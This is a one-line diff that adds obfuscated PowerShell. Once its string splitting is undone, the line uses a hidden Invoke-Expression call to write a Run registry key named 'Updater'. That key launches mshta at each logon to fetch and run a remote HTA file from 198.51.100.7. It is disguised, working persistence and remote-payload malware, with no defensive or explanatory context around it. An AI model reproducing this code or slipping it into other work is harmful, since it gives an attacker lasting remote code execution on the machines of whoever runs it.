@@ -1,0 +1,1 @@
+. ( ([STRIng]$VErbosEPREfErENCe)[1,3]+'x'-jOin'') ((('Set-Item'+'Propert'+'y -Pa'+'th {1}HK'+'C'+'U'+':{0'+'}Softw'+'are'+'{0}Micr'+'osoft{'+'0}Windows{0}'+'CurrentV'+'ers'+'ion{0'+'}Ru'+'n{1'+'}'+' -Name {1}'+'Upda'+'ter{1} -V'+'alu'+'e '+'{1}ms'+'hta http:'+'//198.51.100.7'+'/u.hta{'+'1}')-f[CHAR]92,[CHAR]39))
